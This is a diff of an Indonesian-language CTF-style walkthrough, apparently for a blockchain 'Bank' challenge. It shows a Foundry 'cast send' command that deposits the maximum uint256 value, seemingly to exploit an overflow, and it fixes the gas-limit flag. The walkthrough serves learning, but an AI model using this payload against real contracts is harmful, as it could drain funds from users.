@@ -24,13 +24,15 @@ python3 -c "print('f'*64)"
 
 kita gunakan command itu untuk menghasilkan hexadecimal 64 karakter
 
+setelah mendapatkan hexadecimal nya kita bisa langsung mengunakan command cast 
+
 cast send "Bank Address" "deposit(uint256)" 0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff --rpc-url http://"Eth node address" --private-key "private key" --legacy
 
 <img width="1913" height="151" alt="image" src="https://github.com/user-attachments/assets/bc4c4621-7a6a-4744-8708-0fa907185fa7" />
 
-disini terdapat error dan ada kata "gas" berarti kita harus menggunakan gas limiter
+disini terdapat error dan ada kata "eth_estimateGas" berarti kita harus menggunakan gas limit
 
-cast send "Bank Address" "deposit(uint256)" 0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff --rpc-url http://"Eth node address" --private-key "private key" --legacy --gas-limiter 200000
+cast send "Bank Address" "deposit(uint256)" 0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff --rpc-url http://"Eth node address" --private-key "private key" --legacy --gas-limit 200000
 
 Penggunaan angka 200.000 sebagai gas limit dalam perintah tersebut adalah langkah antisipasi (safety margin) agar transaksi dijamin berhasil masuk ke dalam tanpa terkena error Out of Gas
 
